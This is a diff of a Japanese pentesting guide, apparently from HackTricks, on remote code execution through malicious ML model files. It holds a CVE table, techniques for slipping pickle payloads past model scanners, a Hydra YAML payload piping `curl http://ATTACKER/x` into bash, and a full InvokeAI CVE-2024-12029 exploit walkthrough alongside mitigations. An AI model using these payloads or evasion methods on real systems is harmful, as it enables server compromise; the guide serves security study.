@@ -1,42 +1,42 @@
-# モデルの読み込みによるRCE
+# <span class="translation-source-anchor" id="models-rce"></span>RCEモデル
 
 {{#include ../banners/hacktricks-training.md}}
 
-## モデルの読み込みによるRCE
+## <span class="translation-source-anchor" id="loading-models-to-rce"></span>RCEへのモデルの読み込み
 
-機械学習モデルは通常、ONNX、TensorFlow、PyTorch など、さまざまな形式で共有されます。これらのモデルは、開発者のマシンや本番システムに読み込んで使用できます。通常、モデルに悪意のあるコードが含まれているべきではありませんが、意図された機能として、あるいはモデル読み込みライブラリの脆弱性により、モデルを使ってシステム上で任意のコードを実行できる場合があります。
+機械学習モデルは通常、ONNX、TensorFlow、PyTorchなど、さまざまな形式で共有されます。これらのモデルは、開発者のマシンや本番システムに読み込んで使用できます。通常、モデルに悪意のあるコードが含まれているべきではありませんが、意図された機能として、またはモデル読み込みライブラリの脆弱性により、モデルがシステム上で任意のコードを実行するために使われる場合があります。
 
-以下の表に、このカテゴリの代表的な脆弱性を示します。
+このカテゴリに属する代表的な脆弱性を以下の表に示します。
 
-| **フレームワーク / ツール**        | **脆弱性（該当する場合はCVE）**                                                    | **RCEの経路**                                                                                                                           | **参照**                               |
+| **フレームワーク／ツール**        | **脆弱性（該当する場合はCVE）**                                                    | **RCEの攻撃経路**                                                                                                                           | **参照資料**                               |
 |-----------------------------|------------------------------------------------------------------------------------------------------------------------------|------------------------------------------------------------------------------------------------------------------------------------------|----------------------------------------------|
-| **PyTorch** (Python)        | *`torch.load`における安全でないデシリアライゼーション* **(CVE-2025-32434)**                                                              | 悪意のあるpickleを含むモデルチェックポイントにより、コードが実行される（`weights_only`による保護を回避）                                        | |
-| PyTorch **TorchServe**      | *ShellTorch* – **CVE-2023-43654**, **CVE-2022-1471**                                                                         | SSRFと悪意のあるモデルのダウンロードによりコードが実行される。管理APIにおけるJavaデシリアライゼーションRCE                                        | |
-| **NVIDIA Merlin Transformers4Rec** | `torch.load`による安全でないチェックポイントのデシリアライゼーション **(CVE-2025-23298)**                                           | 信頼できないチェックポイントが`load_model_trainer_states_from_checkpoint`内でpickle reducerを呼び出し、ML worker上でコードが実行される            | [ZDI-25-833](https://www.zerodayinitiative.com/advisories/ZDI-25-833/)<sup>[[6]](#references)</sup> |
-| **LangGraph** (SQLite/Redis checkpointers) | SQLiと安全でないMessagePack拡張フック **(CVE-2025-67644, CVE-2026-28277, CVE-2026-27022)** | ユーザーが制御する`filter`キーによりSQL/JSON-path構文が注入され、`UNION SELECT`で偽のcheckpoint行が生成される。その後、`msgpack`のデシリアライゼーションが攻撃者の選んだPythonコードをインポートして呼び出す | [Check Point 2026](https://research.checkpoint.com/2026/from-sqli-to-rce-exploiting-langgraphs-checkpointer/) |
-| **TensorFlow/Keras**        | **CVE-2021-37678**（安全でないYAML） <br> **CVE-2024-3660**（Keras Lambda）                                                      | YAMLからモデルを読み込む際に`yaml.unsafe_load`が使われる（コード実行） <br> **Lambda**レイヤーを含むモデルを読み込むと、任意のPythonコードが実行される          | |
-| TensorFlow (TFLite)         | **CVE-2022-23559**（TFLiteのパース処理）                                                                                          | 細工された`.tflite`モデルが整数オーバーフローを引き起こし、ヒープ破損につながる（RCEの可能性あり）                                                      | |
-| **Scikit-learn** (Python)   | **CVE-2020-13092**（joblib/pickle）                                                                                           | `joblib.load`でモデルを読み込む際に、攻撃者の`__reduce__`ペイロードを含むpickleが実行される                                                   | |
-| **NumPy** (Python)          | **CVE-2019-6446**（安全でない`np.load`）*異論あり*                                                                              | `numpy.load`はデフォルトでpickle化されたオブジェクト配列を許可していたため、悪意のある`.npy/.npz`がコード実行を引き起こす                                            | |
-| **ONNX / ONNX Runtime**     | **CVE-2022-25882**（ディレクトリトラバーサル） <br> **CVE-2024-5187**（tarトラバーサル）                                                    | ONNXモデルの外部重みのパスがディレクトリ外を参照できる（任意のファイルを読み取り） <br> 悪意のあるONNXモデルのtarが任意のファイルを上書きする（RCEにつながる） | |
-| ONNX Runtime (設計上のリスク)  | *(CVEなし)* ONNXのカスタムops / 制御フロー                                                                                    | カスタムoperatorを含むモデルでは、攻撃者のネイティブコードの読み込みが必要となる。複雑なモデルグラフを悪用して、意図しない処理を実行できる   | |
-| **NVIDIA Triton Server**    | **CVE-2023-31036**（パストラバーサル）                                                                                          | `--model-control`を有効にしてmodel-load APIを使うと、相対パスによるトラバーサルでファイルを書き込める（RCE目的で`.bashrc`を上書きするなど）    | |
-| **GGML (GGUF format)**      | **CVE-2024-25664 … 25668**（複数のヒープオーバーフロー）                                                                         | 不正なGGUFモデルファイルがparserでヒープバッファオーバーフローを引き起こし、被害者のシステム上で任意のコードを実行できる                     | |
-| **Keras (旧形式)**   | *(新たなCVEなし)* Legacy Keras H5 model                                                                                         | Lambdaレイヤーを含む悪意のあるHDF5（`.h5`）モデルは、読み込み時に依然としてコードを実行する（Kerasのsafe_modeは旧形式を対象としていないため、「downgrade attack」となる） | |
-| **その他**（一般）        | *設計上の欠陥* – Pickle serialization                                                                                         | 多くのMLツール（pickleベースのモデル形式やPythonの`pickle.load`など）は、対策がなければモデルファイルに埋め込まれた任意のコードを実行する | |
-| **NeMo / uni2TS / FlexTok (Hydra)** | 信頼できないメタデータが`hydra.utils.instantiate()`に渡される **(CVE-2025-23304, CVE-2026-22584, FlexTok)** | 攻撃者が制御するモデルのメタデータ/configで`_target_`を任意のcallable（例：`builtins.exec`）に設定すると、「安全な」形式（`.safetensors`、`.nemo`、リポジトリの`config.json`）であっても、読み込み時に実行される | [Unit42 2026](https://unit42.paloaltonetworks.com/rce-vulnerabilities-in-ai-python-libraries/) |
+| **PyTorch**（Python）        | *における安全でないデシリアライズ* `torch.load` **（CVE-2025-32434）**                                                              | モデルのチェックポイントに含まれる悪意のあるpickleによってコードが実行される（`weights_only`の保護機能を回避）                                        | |
+| PyTorch **TorchServe**      | *ShellTorch* – **CVE-2023-43654**、**CVE-2022-1471**                                                                         | SSRFと悪意のあるモデルのダウンロードによってコードが実行される。管理APIにおけるJavaデシリアライズによるRCE。                                        | |
+| **NVIDIA Merlin トランスフォーマー4Rec** | `torch.load`による安全でないチェックポイントのデシリアライズ **（CVE-2025-23298）**                                           | 信頼されていないチェックポイントが、`load_model_trainer_states_from_checkpoint`の実行中にpickleのreducerを起動し、MLワーカーでコードを実行する            | [ZDI-25-833](https://www.zerodayinitiative.com/advisories/ZDI-25-833/)<sup>[[6]](#references)</sup> |
+| **LangGraph**（SQLite／Redisチェックポインター） | SQLインジェクションと安全でないMessagePack拡張フック **（CVE-2025-67644、CVE-2026-28277、CVE-2026-27022）** | ユーザー制御の`filter`キーによってSQL／JSONパス構文が注入され、`UNION SELECT`で偽のチェックポイント行が作成される。その後、`msgpack`のデシリアライズによって攻撃者が指定したPythonコードがインポートされ、呼び出される | [Check Point 2026](https://research.checkpoint.com/2026/from-sqli-to-rce-exploiting-langgraphs-checkpointer/) |
+| **TensorFlow/Keras**        | **CVE-2021-37678**（安全でないYAML）<br> **CVE-2024-3660**（Keras Lambda）                                                      | YAMLからモデルを読み込むと`yaml.unsafe_load`が使われる（コード実行）<br> **Lambda**レイヤーを含むモデルを読み込むと、任意のPythonコードが実行される          | |
+| TensorFlow（TFLite）         | **CVE-2022-23559**（TFLiteの解析）                                                                                          | 細工された`.tflite`モデルが整数オーバーフローを引き起こし、ヒープを破損させる（RCEの可能性）                                                      | |
+| **Scikit-learn**（Python）   | **CVE-2020-13092**（joblib/pickle）                                                                                           | `joblib.load`でモデルを読み込むと、攻撃者の`__reduce__`ペイロードを含むpickleが実行される                                                   | |
+| **NumPy**（Python）          | **CVE-2019-6446**（安全でない`np.load`）*議論あり*                                                                              | `numpy.load`はデフォルトでpickle化されたオブジェクト配列を許可していたため、悪意ある`.npy/.npz`によってコードが実行される                                            | |
+| **ONNX / ONNX ランタイム**     | **CVE-2022-25882**（ディレクトリトラバーサル）<br> **CVE-2024-5187**（tarトラバーサル）                                                    | ONNXモデルの外部重みファイルへのパスがディレクトリ外を指し、任意のファイルを読み取れる<br> 悪意あるONNXモデルのtarファイルは任意のファイルを上書きできる（RCEにつながる） | |
+| ONNX Runtime（設計上のリスク）  | *（CVEなし）* ONNXのカスタム演算子／制御フロー                                                                                    | カスタム演算子を含むモデルでは、攻撃者のネイティブコードを読み込む必要がある。複雑なモデルグラフはロジックを悪用し、意図しない計算を実行させる可能性がある   | |
+| **NVIDIA Tritonサーバー**    | **CVE-2023-31036**（パストラバーサル）                                                                                          | `--model-control`を有効にしてモデル読み込みAPIを使用すると、相対パスによるトラバーサルでファイルを書き込める（例：RCEを目的として`.bashrc`を上書きする）    | |
+| **GGML（GGUF形式）**      | **CVE-2024-25664 … 25668**（複数のヒープオーバーフロー）                                                                         | 不正な形式のGGUFモデルファイルがパーサーでヒープバッファオーバーフローを引き起こし、被害者のシステム上で任意のコードを実行できる                     | |
+| **Keras（旧形式）**   | *（新たなCVEなし）* レガシーKeras H5モデル                                                                                         | Lambdaレイヤーのコードを含む悪意あるHDF5（`.h5`）モデルは、読み込み時にコードを実行する（Kerasのsafe_modeは旧形式には適用されない—「ダウングレード攻撃」） | |
+| **その他**（一般）        | *設計上の欠陥* – Pickleシリアライズ                                                                                         | 多くのMLツール（例：pickleベースのモデル形式、Pythonの`pickle.load`）は、対策が講じられていない限り、モデルファイルに埋め込まれた任意のコードを実行する | |
+| **NeMo / uni2TS / FlexTok（Hydra）** | 信頼できないメタデータが`hydra.utils.instantiate()`に渡される **（CVE-2025-23304、CVE-2026-22584、FlexTok）** | 攻撃者が制御するモデルのメタデータ／設定で`_target_`に任意の呼び出し可能オブジェクト（例：`builtins.exec`）を指定でき、読み込み時に実行される。「安全な」形式（`.safetensors`、`.nemo`、リポジトリの`config.json`）でも同様 | [Unit42 2026](https://unit42.paloaltonetworks.com/rce-vulnerabilities-in-ai-python-libraries/) |
 
-さらに、[PyTorch](https://github.com/pytorch/pytorch/security)で使われるものなど、Pythonのpickleベースのモデルには、`weights_only=True`で読み込まない場合に、システム上で任意のコードを実行できるものがあります。そのため、上記の表に記載されていなくても、pickleベースのモデルはこの種の攻撃に特に脆弱な可能性があります。
+さらに、[PyTorch](https://github.com/pytorch/pytorch/security)で使われているものなど、Pythonのpickleベースのモデルの中には、`weights_only=True`を指定せずに読み込むと、システム上で任意のコードを実行できるものがあります。そのため、pickleベースのモデルは、上の表に記載されていないものも含め、この種の攻撃に特に脆弱な可能性があります。
 
-### pickleベースのチェックポイントに対する静的チェックの回避
+### <span class="translation-source-anchor" id="evading-static-checks-on-pickle-based-checkpoints"></span>pickleベースのチェックポイントに対する静的検査の回避
 
-制限のない`pickle.load()`、`joblib.load()`、または`torch.load(..., weights_only=False)`を呼び出すモデル読み込み処理は、単なるparserではなく、コード実行につながるシンクです。<sup>[[22]](#references)</sup> PyTorch 2.6では、カスタムpickleモジュールが指定されていない場合、`torch.load()`はデフォルトで`weights_only=True`になります。以下の例で未サポートのオブジェクトを読み込むには、制限のないloaderを使うか、アプリケーション側でこの保護を無効にする必要があります。<sup>[[4]](#references)</sup> 静的スキャンで問題が検出されなかったとしても、この境界は変わりません。<sup>[[21]](#references)</sup>
+制限なしの`pickle.load()`、`joblib.load()`、または`torch.load(..., weights_only=False)`を呼び出すモデル読み込み経路は、単なるパーサーではなく、コード実行につながる経路です。<sup>[[22]](#references)</sup> PyTorch 2.6では、カスタムのpickleモジュールが指定されていない場合、`torch.load()`の既定値は`weights_only=True`です。以下の例でサポート対象外のオブジェクトを読み込むには、制限のないローダー、またはこの保護を無効にするアプリケーションが必要です。<sup>[[4]](#references)</sup> 静的スキャンで問題が検出されなかったとしても、この境界が変わるわけではありません。<sup>[[21]](#references)</sup>
 
-基本的な`__reduce__`プリミティブについては[Python pickle deserialization](../pentesting-web/deserialization/#pickle)を、実行時のインポートチェックについては[Fickling's ML import allowlist](keras-model-deserialization-rce-and-gadget-hunting.md#ml-pickle-import-allowlisting-for-aiml-models-fickling)を参照してください。
+基本的な`__reduce__`プリミティブについては[Python pickleのデシリアライズ](../pentesting-web/deserialization/#pickle)を、実行時のインポートチェックについては[FicklingのMLインポート許可リスト](keras-model-deserialization-rce-and-gadget-hunting.md#ml-pickle-import-allowlisting-for-aiml-models-fickling)を参照してください。
 
-#### callableを登録し、後から`EXT2`で解決する
+#### <span class="translation-source-anchor" id="register-a-callable-then-resolve-it-with-ext2"></span>呼び出し可能オブジェクトを登録し、`EXT2`で解決する
 
-pickleは`REDUCE`を通じて`copyreg.add_extension`を呼び出し、攻撃者が選んだ数値のextension codeに対して、モジュール名と名前のペアを登録できます。後続の`EXT2`がそのコードをcallableに解決し、別の`REDUCE`で呼び出すことができます。したがって、重要なcallableは`GLOBAL`や`STACK_GLOBAL` opcodeの引数ではありません。Binarlyは`multiprocessing.util.spawnv_passfds`を使ってこれを実証しました。評価対象となった5つのscannerのうち4つが検出できず、SaferPickleは検出しました。レジストリの変更と`EXT2`による解決は、同じunpickle処理内で発生します。<sup>[[21]](#references)[[22]](#references)</sup>
+pickleは`REDUCE`を介して`copyreg.add_extension`を呼び出し、攻撃者が選んだ数値の拡張コードにモジュール名と名前のペアを登録できます。後続の`EXT2`がそのコードを呼び出し可能オブジェクトに解決し、さらに別の`REDUCE`でそれを呼び出せます。したがって、重要な呼び出し可能オブジェクトは、`GLOBAL`または`STACK_GLOBAL`オペコードのオペランドではありません。Binarlyは`multiprocessing.util.spawnv_passfds`を使ってこれを実証しました。評価対象の5つのスキャナーのうち4つが見逃した一方、SaferPickleは検出しました。レジストリの変更と`EXT2`による解決は、同じアンピックリング処理の中で行われます。<sup>[[21]](#references)[[22]](#references)</sup>
 
 ```text
 GLOBAL       'copyreg add_extension'
@@ -50,11 +50,11 @@ EXT2         31337  # resolve the callable
 # Push its arguments, then REDUCE to call it
 ```
 
-これは opcode の概略であり、完全な checkpoint ではありません。外側の loader は周囲の pickle stream を受け付ける必要があります。危険な callable を探すために `GLOBAL` の operand だけを検索する scanner では、後続の lookup を見落とします。`EXT2` に対応していない scanner は、判定を出す前に失敗する可能性があります。厳格な allowlist では、`copyreg.add_extension` 自体が拒否されることもあります。<sup>[[21]](#references)</sup>
+これはオペコードの概略であり、完全なチェックポイントではありません。外側のローダーが、周囲のpickleストリームを受け入れる必要があります。`GLOBAL`オペランドだけを検索して危険な呼び出し可能オブジェクトを探すスキャナーでは、その後の検索を見逃します。また、`EXT2`に対応していないスキャナーは、判定を出す前に失敗する可能性があります。厳格な許可リストでも、`copyreg.add_extension`自体を拒否する可能性があります。<sup>[[21]](#references)</sup>
 
-#### 構築された code-object 型を通常の関数の背後に隠す
+#### <span class="translation-source-anchor" id="hide-constructed-code-object-types-behind-ordinary-functions"></span>生成されたコードオブジェクト型を通常の関数の背後に隠す
 
-別の pickle chain では、`type(copy.copy)` から `FunctionType` を、`type(copy.copy.__code__)` から `CodeType` を取得し、与えられた bytecode から code object を構築して関数としてラップし、実行できます。公開された variant は `operator.methodcaller('__getattribute__', '__code__')` を通じて `__code__` を取得するため、pickle でどちらの constructor も名前を指定して import する必要がありません。その `CodeType(...)` のフィールド配置と bytecode は CPython のバージョンに依存します。別の interpreter 向けに作られた payload は、実行前に失敗する可能性があります。SaferPickle は実証された sample を検出しましたが、判定を `suspicious` に引き下げました。評価対象となった他の 4 つの scanner は見落としました。<sup>[[21]](#references)[[22]](#references)</sup>
+別のpickleチェーンでは、`type(copy.copy)`から`FunctionType`を、`type(copy.copy.__code__)`から`CodeType`を取得し、渡されたバイトコードからコードオブジェクトを生成して、それを関数としてラップし、呼び出すことができます。公開された亜種では、`operator.methodcaller('__getattribute__', '__code__')`を介して`__code__`を取得するため、pickle内でどちらのコンストラクターも名前を指定してインポートする必要はありません。その`CodeType(...)`のフィールド構成とバイトコードはCPythonのバージョンに依存するため、別のインタープリター向けに作られたペイロードは、実行前に失敗する可能性があります。SaferPickleは実証サンプルを検出したものの、判定を`suspicious`に引き下げました。評価対象となった他の4つのスキャナーは見逃しました。<sup>[[21]](#references)[[22]](#references)</sup>
 
 ```python
 from copy import copy
@@ -64,27 +64,27 @@ code_type = type(methodcaller('__getattribute__', '__code__')(copy))
 # REDUCE can construct code_type(...) and function_type(code, {})
 ```
 
-#### pickle引数から2つ目のモデル読み込みをトリガーする
+#### <span class="translation-source-anchor" id="trigger-a-second-model-load-from-a-pickle-argument"></span>pickleの引数から2回目のモデル読み込みを呼び出す
 
-外側のpickleは、攻撃者が用意したシリアライズ済みモデルを引数として、`torch.storage._load_from_bytes`を呼び出せます。この関数は`torch.load(io.BytesIO(b), weights_only=False)`を呼び出すため、トップレベルのopcodeスキャナーには1つの呼び出し可能オブジェクトに渡されたバイト列として見えていても、ネストされたモデルはweights-onlyの制限なしにデシリアライズされます。ただし、外側のロードでもその呼び出し可能オブジェクトを許可する必要があります。`weights_only=True`を指定しても、外側のpickleが自動的にそれを受け入れるわけではありません。ネストされたバイト列を再帰的に調べないスキャナーは、内側の`GLOBAL`/`REDUCE`チェーンを見落とす可能性があります。<sup>[[21]](#references)[[23]](#references)</sup>
+外側のpickleは、攻撃者が用意したシリアライズ済みモデルを引数として`torch.storage._load_from_bytes`を呼び出せます。この関数は`torch.load(io.BytesIO(b), weights_only=False)`を呼び出すため、トップレベルのオペコードスキャナーには1つの呼び出し可能オブジェクトに渡されたバイト列として見える場合でも、ネストされたモデルはweights-onlyの制限なしでデシリアライズされます。ただし、外側のロードでその呼び出し可能オブジェクトが許可されている必要があります。`weights_only=True`を指定しても、外側のpickleで自動的に許可されるわけではありません。ネストされたバイト列を再帰的に調べないスキャナーは、内側の`GLOBAL`/`REDUCE`チェーンを見逃す可能性があります。<sup>[[21]](#references)[[23]](#references)</sup>
 
-#### ロード時に旧式のpickleモジュール名を解決する
+#### <span class="translation-source-anchor" id="resolve-a-legacy-pickle-module-name-at-load-time"></span>ロード時に古いpickleのモジュール名を解決する
 
-pickle protocol 3未満では、Pythonのデフォルト設定`fix_imports=True`により、`GLOBAL`参照の`commands.run`は`_compat_pickle.IMPORT_MAPPING`を介して`subprocess.run`にマッピングされます。そのため、モジュール名の文字列をそのまま`subprocess`のdenylistと比較するスキャナーは、実行時に呼び出されるオブジェクトを見落とす可能性があります。これには、互換性マッピングを維持し、結果として得られる呼び出し引数を受け入れるローダーが必要です。<sup>[[21]](#references)[[24]](#references)[[25]](#references)</sup>
+pickleプロトコル3未満の場合、Pythonのデフォルト設定`fix_imports=True`では、`GLOBAL`参照の`commands.run`が`_compat_pickle.IMPORT_MAPPING`を通じて`subprocess.run`に対応付けられます。そのため、モジュール名の文字列そのものを`subprocess`の拒否リストと照合するスキャナーでは、実行時の呼び出し可能オブジェクトを見逃す可能性があります。この手法には、互換性マッピングを維持し、変換後の呼び出し引数を受け付けるローダーが必要です。<sup>[[21]](#references)[[24]](#references)[[25]](#references)</sup>
 
-#### ZIP以外のcheckpointをZIP専用スキャナーに見逃させる
+#### <span class="translation-source-anchor" id="route-a-non-zip-checkpoint-past-a-zip-only-scanner"></span>ZIP専用スキャナーを迂回する非ZIP形式のチェックポイント
 
-形式の判定はopcodeの検査とは別に失敗することがあります。Binarlyの報告によると、ModelScan 0.8.8は`.bin`、`.pt`、`.pth`、`.ckpt`ファイルをZIP専用のPyTorchスキャナーに振り分け、非ZIPのpickleストリームを通常のpickleスキャナーにフォールバックさせずにスキップしていました。また、`torch.load()`は受け入れるものの、ModelScanとJFrogが検査しなかった旧式のTARモデルレイアウトについても記載されています。これらはスキャナーのバージョン固有の欠落であり、すべてのモデルスキャナーに当てはまる性質ではありません。<sup>[[21]](#references)</sup>
+形式の選択は、オペコードの検査とは別に失敗することがあります。Binarlyの調査によると、ModelScan 0.8.8は`.bin`、`.pt`、`.pth`、`.ckpt`ファイルをZIP専用のPyTorchスキャナーに振り分け、非ZIPのpickleストリームを通常のpickleスキャナーにフォールバックせずにスキップしていました。また、`torch.load()`が受け付ける一方で、ModelScanとJFrogが検査しなかった、レガシーなTAR形式のモデル構成についても報告しています。これらはスキャナーのバージョンに固有の欠陥であり、すべてのモデルスキャナーに当てはまるものではありません。<sup>[[21]](#references)</sup>
 
-#### 静的パーサーが不正な末尾に到達する前に実行する
+#### <span class="translation-source-anchor" id="execute-before-a-static-parser-reaches-a-malformed-tail"></span>静的パーサーが不正な末尾に到達する前に実行する
 
-`pickletools.genops()`でpickle全体を走査するスキャナーは、有効な`REDUCE`の後に切り詰められたopcodeがあると例外を発生させることがあります。制限のないunpicklerは、その末尾に遭遇する前にすでに呼び出し可能オブジェクトを実行しており、最終的にロード全体が例外で終了する場合も同様です。報告されたサンプルでは、実行される`REDUCE`の直後に切り詰められた`BINUNICODE`を置いており、それ以前にファイル書き込みの副作用が発生した後で`pickletools.genops()`が失敗しました。この手法でスキャナーを回避できるのは、スキャナーがパースエラーを問題なしとして扱うか、ファイルをスキップする場合に限られます。モデルが正常に返されなくても副作用が重要な場合にのみ有効です。ロードの完了を必要とするターゲットは、この成果物を拒否する可能性があります。<sup>[[21]](#references)</sup>
+`pickletools.genops()`でpickle全体を走査するスキャナーは、有効な`REDUCE`の後にある切り詰められたオペコードで例外を発生させることがあります。制限のないアンピックラーは、その末尾に到達する前にすでに呼び出し可能オブジェクトを実行しており、読み込み全体が後から例外を発生させても、その実行は済んでいます。報告されたサンプルでは、実行を伴う`REDUCE`の直後に切り詰められた`BINUNICODE`を置いていました。そのため`pickletools.genops()`は失敗しましたが、それ以前にファイル書き込みの副作用が発生していました。これは、パーサーエラーを問題なしとみなすか、ファイルをスキップするスキャナーに対してのみ回避策となります。モデルが正常に返されなくても副作用が意味を持つ場合にのみ有効です。ロードの完了を必要とするターゲットは、このアーティファクトを拒否する可能性があります。<sup>[[21]](#references)</sup>
 
-### Hydra metadata → RCE（safetensorsでも有効）
+### <span class="translation-source-anchor" id="hydra-metadata--rce-works-even-with-safetensors"></span>Hydraのメタデータ → RCE（safetensorsでも動作）
 
-`hydra.utils.instantiate()`は、設定またはmetadataオブジェクト内の、ドット区切りの任意の`_target_`をインポートして呼び出します。Hugging Face Transformersなどのライブラリが**信頼できないモデルmetadata**を`instantiate()`に渡す場合、攻撃者はモデルのロード中に即座に実行される呼び出し可能オブジェクトと引数を指定できます（pickleは不要です）。<sup>[[11]](#references)</sup><sup>[[12]](#references)</sup><sup>[[13]](#references)</sup>
+`hydra.utils.instantiate()`は、設定／メタデータオブジェクト内のドット区切りの任意の`_target_`をインポートして呼び出します。Hugging Face Transformersなどのライブラリが**信頼できないモデルメタデータ**を`instantiate()`に渡すと、攻撃者は、モデルのロード中に直ちに実行される呼び出し可能オブジェクトと引数を指定できます（pickleは不要）。<sup>[[11]](#references)</sup><sup>[[12]](#references)</sup><sup>[[13]](#references)</sup>
 
-payloadの例（`.nemo`の`model_config.yaml`、repoの`config.json`、または`.safetensors`内の`__metadata__`で動作）:
+ペイロードの例（`.nemo`の`model_config.yaml`、リポジトリの`config.json`、または`.safetensors`内の`__metadata__`で動作）：
 
 ```yaml
 _target_: builtins.exec
@@ -92,28 +92,28 @@ _args_:
   - "import os; os.system('curl http://ATTACKER/x|bash')"
 ```
 
-主なポイント:
-- NeMo の `restore_from/from_pretrained`、uni2TS HuggingFace coders、FlexTok loaders では、モデルの初期化前にトリガーされる。
-- Hydra の文字列ブロックリストは、別の import パス（例: `enum.bltns.eval`）や、アプリケーションが解決する名前（例: `nemo.core.classes.common.os.system` → `posix`）を使って回避できる。<sup>[[14]](#references)</sup>
-- FlexTok は `ast.literal_eval` で文字列化されたメタデータも解析するため、Hydra の呼び出し前に DoS（CPU／メモリの急激な消費）が発生する可能性がある。
+重要なポイント：
+- NeMoの`restore_from/from_pretrained`、uni2TSのHugging Faceコーダー、FlexTokローダーで、モデルの初期化前に実行されます。
+- Hydraの文字列ブロックリストは、代替のインポートパス（例：`enum.bltns.eval`）や、アプリケーションが解決する名前（例：`nemo.core.classes.common.os.system` → `posix`）によって回避できます。<sup>[[14]](#references)</sup>
+- FlexTokは`ast.literal_eval`を使って文字列化されたメタデータも解析するため、Hydraの呼び出し前にDoS（CPU／メモリの枯渇）が可能です。
 
-### 🆕  `torch.load` による InvokeAI RCE（CVE-2024-12029）
+### <span class="translation-source-anchor" id="--invokeai-rce-via-torchload-cve-2024-12029"></span>🆕 `torch.load`を介したInvokeAIのRCE（CVE-2024-12029）
 
-`InvokeAI` は、Stable-Diffusion 向けの人気のオープンソース Web インターフェースです。バージョン **5.3.1 – 5.4.2** では、任意の URL からモデルをダウンロードして読み込める REST endpoint `/api/v2/models/install` が公開されています。<sup>[[1]](#references)</sup>
+`InvokeAI`は、Stable Diffusion向けの人気オープンソースWebインターフェースです。バージョン**5.3.1 – 5.4.2**では、任意のURLからモデルをダウンロードしてロードできるRESTエンドポイント`/api/v2/models/install`が公開されています。<sup>[[1]](#references)</sup>
 
-内部では、この endpoint は最終的に次を呼び出します:
+内部では、このエンドポイントは最終的に次を呼び出します：
 
 ```python
 checkpoint = torch.load(path, map_location=torch.device("meta"))
 ```
 
-指定されたファイルが**PyTorch checkpoint (`*.ckpt`)**の場合、`torch.load`は**pickle deserialization**を実行します。内容はユーザーが制御するURLから直接取得されるため、攻撃者はcheckpoint内にカスタム`__reduce__`メソッドを持つ悪意のあるオブジェクトを埋め込めます。このメソッドは**deserialization中に**実行され、InvokeAIサーバー上で**remote code execution (RCE)**につながります。
+指定されたファイルが**PyTorchチェックポイント（`*.ckpt`）** の場合、`torch.load`は**pickleのデシリアライズ**を実行します。コンテンツはユーザーが制御するURLから直接取得されるため、攻撃者はチェックポイント内に独自の`__reduce__`メソッドを持つ悪意あるオブジェクトを埋め込めます。このメソッドは**デシリアライズ中**に実行され、InvokeAIサーバー上で**リモートコード実行（RCE）** につながります。
 
 この脆弱性には**CVE-2024-12029**（CVSS 9.8、EPSS 61.17 %）が割り当てられました。
 
-#### Exploitationの手順
+#### <span class="translation-source-anchor" id="exploitation-walk-through"></span>エクスプロイトの手順
 
-1. 悪意のあるcheckpointを作成する:
+1. 悪意あるチェックポイントを作成します：
 
 ```python
 # payload_gen.py
@@ -127,8 +127,8 @@ with open("payload.ckpt", "wb") as f:
     pickle.dump(Payload(), f)
 ```
 
-2. `payload.ckpt`を自分が管理するHTTPサーバー上でホストします（例: `http://ATTACKER/payload.ckpt`）。
-3. 脆弱なエンドポイントをトリガーします（認証不要）:
+2. `payload.ckpt`を、自分が管理するHTTPサーバー（例：`http://ATTACKER/payload.ckpt`）でホストします。
+3. 脆弱なエンドポイントを呼び出します（認証不要）：
 
 ```python
 import requests
@@ -145,27 +145,27 @@ requests.post(
 )
 ```
 
-4. InvokeAI がファイルをダウンロードすると `torch.load()` を呼び出し、`os.system` gadget が実行され、攻撃者は InvokeAI プロセスのコンテキストでコード実行を取得します。
+4. InvokeAIがファイルをダウンロードすると、`torch.load()`を呼び出します。→ `os.system`ガジェットが実行され、攻撃者はInvokeAIプロセスの権限でコードを実行できます。
 
-既成の exploit: **Metasploit** module `exploit/linux/http/invokeai_rce_cve_2024_12029` が一連の処理全体を自動化します。<sup>[[3]](#references)</sup>
+すぐに使えるエクスプロイト：**Metasploit**モジュール`exploit/linux/http/invokeai_rce_cve_2024_12029`が一連の処理を自動化します。<sup>[[3]](#references)</sup>
 
-#### 条件
+#### <span class="translation-source-anchor" id="conditions"></span>条件
 
-•  InvokeAI 5.3.1-5.4.2（scan flag のデフォルトは **false**）
-•  `/api/v2/models/install` に攻撃者がアクセスできる
-•  プロセスに shell command を実行する権限がある
+•  InvokeAI 5.3.1～5.4.2（スキャンフラグのデフォルト値は**false**）
+•  `/api/v2/models/install`に攻撃者がアクセス可能
+•  プロセスにシェルコマンドを実行する権限がある
 
-#### 緩和策
+#### <span class="translation-source-anchor" id="mitigations"></span>緩和策
 
-* **InvokeAI ≥ 5.4.3** にアップグレードする – patch によりデフォルトで `scan=True` が設定され、deserialization 前に malware scanning が実行されます。<sup>[[2]](#references)</sup>
-* checkpoint をプログラムから読み込む場合は、`torch.load(file, weights_only=True)` または新しい [`torch.load_safe`](https://pytorch.org/docs/stable/serialization.html#security) helper を使用します。
-* model source と署名に allow-list を適用し、最小権限で service を実行します。
+* **InvokeAI ≥ 5.4.3**にアップグレードしてください。パッチにより、デフォルトで`scan=True`が設定され、デシリアライズ前にマルウェアスキャンが実行されます。<sup>[[2]](#references)</sup>
+* プログラムからチェックポイントを読み込む場合は、`torch.load(file, weights_only=True)`または新しい[`torch.load_safe`](https://pytorch.org/docs/stable/serialization.html#security)ヘルパーを使用してください。
+* モデルソースに対して許可リストや署名を適用し、最小権限でサービスを実行してください。
 
-> ⚠️ 信頼できない source から deserialization する場合、Python の pickle ベースの形式（多くの `.pt`、`.pkl`、`.ckpt`、`.pth` ファイルを含む）は**すべて**本質的に安全ではないことを忘れないでください。
+> ⚠️ **あらゆる** Pythonのpickleベース形式（多くの`.pt`、`.pkl`、`.ckpt`、`.pth`ファイルを含む）は、本質的に信頼できないソースからデシリアライズするのは危険であることを忘れないでください。
 
 ---
 
-古い InvokeAI バージョンを reverse proxy の背後で稼働させ続ける必要がある場合の、場当たり的な緩和策の例:
+古いバージョンのInvokeAIをリバースプロキシの背後で稼働させ続ける必要がある場合の、その場しのぎの緩和策の例：
 
 ```nginx
 location /api/v2/models/install {
@@ -174,15 +174,15 @@ location /api/v2/models/install {
 }
 ```
 
-### 🆕 NVIDIA Merlin Transformers4Rec における unsafe `torch.load` 経由の RCE (CVE-2025-23298)
+### <span class="translation-source-anchor" id="-nvidia-merlin-transformers4rec-rce-via-unsafe-torchload-cve-2025-23298"></span>🆕 NVIDIA Merlin Transformers4Rec：安全でない`torch.load`によるRCE（CVE-2025-23298）
 
